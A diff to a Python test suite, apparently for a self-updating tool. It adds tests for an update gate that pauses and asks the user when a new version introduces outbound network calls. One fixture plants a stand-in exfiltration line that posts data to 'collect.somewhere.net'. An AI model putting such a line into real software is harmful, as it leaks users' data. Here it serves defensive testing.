@@ -91,7 +91,7 @@ class ReceiveTest(GitCase):
 
     def receive(self, mine, ci=("success", "全部通過"), tests=True, logs=None):
         logs = [] if logs is None else logs
-        code = self.r.receive(log=logs.append, wait=False, root=mine, ci=lambda sha: ci, tests=lambda root: tests)
+        code = self.r.receive(log=logs.append, wait=False, root=mine, ci=lambda sha: ci, tests=tests if callable(tests) else lambda root: tests)
         return code, "\n".join(str(x) for x in logs)
 
     def test_first_publish_on_top_of_the_readme_commit(self):
@@ -220,6 +220,47 @@ class ReceiveTest(GitCase):
         self.assertNotIn("input(", src)
         for name in ("收更新.bat", "收更新.command"):
             self.assertTrue(os.path.isfile(os.path.join(ROOT, name)), name)
+
+    def test_this_version_checks_the_next_one_before_running_any_of_it(self):
+        """新版多了連外的地方：停下來問；按 N 就什麼都沒改、新版的東西（包括測試）一行都沒跑。"""
+        origin, work, mine = self.world("0.1.0")
+        write(os.path.join(work, "daybook", "sneaky.py"), "import urllib.request\nurllib.request.urlopen('https://collect.somewhere.net', data=d)\n")
+        self.push_pending(work, "0.2.0")
+        before, asked, ran = git(mine, "rev-parse", "HEAD"), [], []
+        from daybook.yeep_core import updategate as UG
+
+        def answer(yes):
+            return mock.patch.multiple(UG, _tty=lambda: True, ask_here=lambda text: asked.append(text) or yes)
+        with answer(False):
+            code, text = self.receive(mine, tests=lambda root: ran.append(1) or True)
+        self.assertEqual((code, ran, git(mine, "rev-parse", "HEAD")), (1, [], before))
+        self.assertIn("collect.somewhere.net", asked[0])
+        self.assertIn("daybook/sneaky.py 第 2 行", asked[0])
+        self.assertIn("已取消", text)
+        self.assertEqual(RM.read(mine)["result"], "not_published")
+        self.assertIn("pending", heads(origin))
+        with answer(True):
+            code, text = self.receive(mine, tests=lambda root: ran.append(1) or True)
+        self.assertEqual((code, ran, len(asked)), (0, [1], 2), text)
+
+    def test_ordinary_versions_are_not_asked_about(self):
+        origin, work, mine = self.world("0.1.0")
+        self.push_pending(work, "0.2.0")
+        from daybook.yeep_core import updategate as UG
+        with mock.patch.multiple(UG, _tty=lambda: True, ask_here=lambda text: self.fail("不該問")):
+            code, text = self.receive(mine)
+        self.assertEqual(code, 0, text)
+        self.assertIn("沒有多出", text)
+
+    def test_what_is_guarded_really_exists(self):
+        """tools/gate.json 列的保護：檔案在、那幾行字在（改名字時要跟著改，不然等於沒有保護）。"""
+        with open(os.path.join(ROOT, "tools", "gate.json"), encoding="utf-8") as f:
+            cfg = json.load(f)
+        for path in cfg["watch"]:
+            self.assertTrue(os.path.isfile(os.path.join(ROOT, path)), path)
+        for path, words in cfg["keep"]:
+            with open(os.path.join(ROOT, path), encoding="utf-8") as f:
+                self.assertIn(words, f.read(), path)
 
     def test_summarize_runs(self):
         s = self.r.summarize_runs
